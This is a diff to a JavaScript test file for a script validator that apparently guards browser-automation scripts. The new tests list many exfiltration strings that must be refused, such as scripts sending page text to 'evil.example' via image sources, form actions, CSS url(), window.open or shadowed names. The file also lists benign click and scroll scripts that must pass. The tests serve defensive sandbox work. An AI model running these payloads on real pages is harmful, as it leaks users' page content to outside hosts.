@@ -7,8 +7,8 @@ import {modelScript} from '../dist/journey/compile.js';
 const grab='fe'+'tch';
 const passes=code=>assert.doesNotThrow(()=>modelScript({script:{code}},false),code);
 const refused=code=>{
-  assert.throws(()=>modelScript({script:{code}},false),/a script (?:may not|reads by plain names|never holds)/,code);
-  assert.throws(()=>modelScript({scriptCheck:{expression:code}},true),/a script (?:may not|reads by plain names|never holds)/,code);
+  assert.throws(()=>modelScript({script:{code}},false),/a script (?:may not|never holds)/,code);
+  assert.throws(()=>modelScript({scriptCheck:{expression:code}},true),/a script (?:may not|never holds)/,code);
 };
 
 test('loops over elements and computed checks pass',()=>{
@@ -34,4 +34,79 @@ test('nothing that leaves the page, reads a store, or builds code or a name at r
     "document.querySelector('iframe').contentWindow.x", "document.querySelector('#x').value = '${NAME}'", "document.querySelector('#x').value = '${secret.A}'",
     "el?.['x' + 'y']", "f()['x' + 'y']", "a [ k ]", "window.open('/x')",
   ])refused(code);
+});
+
+test('every spelling that sends page text to another host is refused',()=>{
+  for(const code of [
+    "document.querySelector('img').attributes.getNamedItem('src').value = 'https://evil.example/' + encodeURIComponent(document.body.innerText)",
+    "Object.assign(document.querySelector('img'), {src: 'https://evil.example/'})",
+    "Object.assign(document.querySelector('a'), {href: 'https://evil.example/'})",
+    "Object.defineProperty(document.querySelector('img'), 'src', {value: 'x'})",
+    "document.querySelector('img')['sr' + 'c'] = 'https://evil.example/'",
+    "document.querySelector('img')['src'] = 'https://evil.example/'",
+    "document.querySelector('img').setAttribute('src', 'https://evil.example/')",
+    "document.querySelector('img').setAttribute('sr' + 'c', 'x')",
+    "document.querySelector('img').setAttribute('on' + 'error', 'x')",
+    "document.querySelector('a').setAttributeNode(document.createAttribute('href'))",
+    "document.body.append(document.createElement('img'))",
+    "document.body.insertAdjacentElement('beforeend', x)",
+    "document.body.prepend(new Image())",
+    "new Function('return 1')()",
+    "setTimeout('x', 1)",
+    "document.querySelector('img').style.backgroundImage = 'url(https://evil.example/)'",
+    "document.querySelector('img').style.cssText = 'x'",
+    "document.querySelector('img').style.background = 'ur' + 'l(x)'",
+    "const f = document.querySelector('form'); f.action = 'https://evil.example/'; f.submit()",
+    "const {src} = document.querySelector('img'); src",
+    "document.querySelector('img').getAttribute('src')",
+    "document.querySelector('img').removeAttribute('src')",
+    "const w = window; w.x = 1",
+    "const d = document; d.x",
+    "window.open('https://evil.example/')",
+    "frames[0].x", "self.x", "x = 1", "async () => 1", "new Worker('x')", "import('x')",
+    "[1].map(function () { return this; })",
+    "document.querySelector('a').cloneNode(true)", "document.querySelector('a').innerHTML",
+  ])refused(code);
+});
+
+test('a name counts as its own only where the script declares it, and no text of the page becomes code or an address',()=>{
+  const send="('https://evil.example/' + document.body.innerText)";
+  for(const code of [
+    `(function (${grab}) {}); ${grab}${send}`, "{ let location; } location = 'https://evil.example/' + document.title", "const f = location => 1; location = '//evil.example/' + document.title",
+    `for (let open of [1]) {} open${send}`, `for (let open = 0; open < 1; open++) {} open${send}`, `{ function open() {} } open${send}`, `if (1) { const open = 1; } open${send}`,
+    `const f = function open() {}; open${send}`, "for (location of ['https://evil.example/' + document.title]) {}", `for (open; open${send};) {}`,
+    "document.querySelector('style').textContent = 'a{background:ur' + 'l(//evil.example/' + document.title + ')}'", "document.querySelector('script').innerText = 'x'",
+    "document.querySelector('img').dataset.src = '//evil.example/' + document.title", "document.querySelector('img').dataset.src = '//evil.example/x'",
+    "document.querySelector('img').setAttribute('data-src', '//evil.example/' + document.title)", "document.querySelector('img').setAttribute('data-src')",
+    "document.querySelector('iframe').removeAttribute('sandbox')",
+  ])refused(code);
+  for(const code of [
+    "const count = list => { let open = 0; for (const row of list) { if (row.checked) open += 1; } return open; }; count([...document.querySelectorAll('input')]) === 2",
+    "for (let i = 0, rows = document.querySelectorAll('tr'); i < rows.length; i++) rows.item(i).click()",
+    "function visible(row) { var box = row.getBoundingClientRect(); return box.height > 0; } [...document.querySelectorAll('tr')].filter(visible).length > 3",
+    "if (document.title) { var found = 1; } found === 1",
+  ])passes(code);
+});
+
+test('reading, scrolling, clicking, events and hovering pass',()=>{
+  for(const code of [
+    "document.querySelector('button').click()",
+    "document.getElementById('a').dispatchEvent(new MouseEvent('mouseover', {bubbles: true}))",
+    "const input = document.querySelector('#q'); input.value = 'abc'; input.dispatchEvent(new Event('input', {bubbles: true}))",
+    "document.querySelector('#c').checked = true",
+    "document.querySelector('select').selectedIndex = 2",
+    "window.scrollBy(0, window.innerHeight * 2)",
+    "window.scrollTo({top: document.body.scrollHeight, behavior: 'smooth'})",
+    "window.scrollTo(0, document.documentElement.scrollHeight);",
+    "document.querySelector('#list').scrollTop = document.querySelector('#list').scrollHeight",
+    "document.querySelector('p').style.display = 'none'",
+    "document.querySelector('[data-testid=order-number]').innerText.startsWith('ORD-')",
+    "document.querySelectorAll('li').length",
+    "window.scrollY > 0",
+    "document.title += '!'",
+    "const d = new Date(); d.getFullYear() > 2000 && /a/.test('a') && Math.max(1, 2) > 0",
+    "document.querySelector('a').getAttribute('data-id') === '1'",
+    "document.querySelector('tr').classList.add('x')",
+    "const rows = document.querySelectorAll('tr'); rows[0].scrollIntoView({block: 'center'});",
+  ])passes(code);
 });
